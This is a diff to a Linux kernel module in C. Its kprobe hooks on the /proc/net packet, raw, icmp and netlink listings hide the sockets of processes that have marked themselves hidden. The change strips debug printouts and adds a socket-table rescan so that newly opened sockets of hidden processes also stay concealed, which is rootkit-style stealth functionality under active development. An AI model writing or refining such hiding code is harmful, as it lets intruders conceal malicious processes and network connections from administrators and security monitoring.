@@ -1312,29 +1312,19 @@ static int hook_unix_seq_show_kp(struct pt_regs *regs)
 static int hook_packet_seq_show_kp(struct pt_regs *regs)
 {
     void *v = (void *)regs->si;
-    /* One-shot liveness probe: C32 still leaks on 3.10/4.4 with the
-     * kprobe registered and nothing skipped. Silence means the site
-     * never fires (symbol resolved but unused/inlined); the line means
-     * the probe fires and the inode verdict missed. */
-    static bool nch_pkt_alive_printed;
-    if (!READ_ONCE(nch_pkt_alive_printed)) {
-        WRITE_ONCE(nch_pkt_alive_printed, true);
-        pr_err("nch: packet kprobe alive (v %px)\n", v);
-    }
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
-        (unsigned long)v < PAGE_SIZE)
+        (unsigned long)v < PAGE_SIZE) {
+        /* The inode table is a snapshot taken when a process hid itself;
+         * sockets opened AFTER that would leak until the next audit
+         * message refreshes the table. Every /proc/net read is rare
+         * enough that one re-scan per reader walk is cheap insurance —
+         * same refresh the ftrace backend does (matrix 50559643956 cell
+         * 3.10: netlink/raw/packet leaked because the kprobe variants
+         * skipped this refresh, so a socket created after prctl stayed
+         * invisible to the inode test for the whole test window). */
+        nch_scan_hidden_process_sockets();
         return 0;
-    /* One-shot verdict probe (see hook_netlink_seq_show_kp). */
-    {
-        static bool nch_pkt_verdict_printed;
-        struct sock *sk2 = hlist_entry((struct hlist_node *)v,
-                                       struct sock, sk_node);
-        if (!READ_ONCE(nch_pkt_verdict_printed)) {
-            WRITE_ONCE(nch_pkt_verdict_printed, true);
-            pr_err("nch: packet kprobe verdict (v %px sk %px hide %d)\n",
-                   v, sk2, packet_sock_hidden(sk2) ? 1 : 0);
-        }
     }
     return packet_sock_hidden(hlist_entry((struct hlist_node *)v,
                                           struct sock, sk_node))
@@ -1344,24 +1334,12 @@ static int hook_raw_seq_show_kp(struct pt_regs *regs)
 {
     void *v = (void *)regs->si;
     struct sock *sk = v;
-    /* One-shot liveness probe (see hook_packet_seq_show_kp). */
-    static bool nch_raw_alive_printed;
-    if (!READ_ONCE(nch_raw_alive_printed)) {
-        WRITE_ONCE(nch_raw_alive_printed, true);
-        pr_err("nch: raw kprobe alive (v %px)\n", v);
-    }
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
-        (unsigned long)v < PAGE_SIZE)
+        (unsigned long)v < PAGE_SIZE) {
+        /* fresh inode table, see hook_packet_seq_show_kp */
+        nch_scan_hidden_process_sockets();
         return 0;
-    /* One-shot verdict probe (see hook_netlink_seq_show_kp). */
-    {
-        static bool nch_raw_verdict_printed;
-        if (!READ_ONCE(nch_raw_verdict_printed)) {
-            WRITE_ONCE(nch_raw_verdict_printed, true);
-            pr_err("nch: raw kprobe verdict (v %px sk %px hide %d)\n",
-                   v, sk, packet_sock_hidden(sk) ? 1 : 0);
-        }
     }
     return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
@@ -1374,8 +1352,11 @@ static int hook_icmp_seq_show_kp(struct pt_regs *regs)
     struct sock *sk = v;
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
-        (unsigned long)v < PAGE_SIZE)
+        (unsigned long)v < PAGE_SIZE) {
+        /* fresh inode table, see hook_packet_seq_show_kp */
+        nch_scan_hidden_process_sockets();
         return 0;
+    }
     return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
 /* KP-P4 kprobe backend: netlink_seq_show(seq, v) — v in si (arg 2).
@@ -1385,27 +1366,12 @@ static int hook_netlink_seq_show_kp(struct pt_regs *regs)
 {
     void *v = (void *)regs->si;
     struct sock *sk = v;
-    /* One-shot liveness probe (see hook_packet_seq_show_kp). */
-    static bool nch_nlk_alive_printed;
-    if (!READ_ONCE(nch_nlk_alive_printed)) {
-        WRITE_ONCE(nch_nlk_alive_printed, true);
-        pr_err("nch: netlink kprobe alive (v %px)\n", v);
-    }
 
     if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
-        (unsigned long)v < PAGE_SIZE)
+        (unsigned long)v < PAGE_SIZE) {
+        /* fresh inode table, see hook_packet_seq_show_kp */
+        nch_scan_hidden_process_sockets();
         return 0;
-    /* One-shot verdict probe: the alive line above only proves the
-     * FIRST call (the seq start token, guarded out). Print the first
-     * REAL row's verdict so the next run separates 'site fires but the
-     * inode verdict misses' from 'site never fires past the token'. */
-    {
-        static bool nch_nlk_verdict_printed;
-        if (!READ_ONCE(nch_nlk_verdict_printed)) {
-            WRITE_ONCE(nch_nlk_verdict_printed, true);
-            pr_err("nch: netlink kprobe verdict (v %px sk %px hide %d)\n",
-                   v, sk, packet_sock_hidden(sk) ? 1 : 0);
-        }
     }
     return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
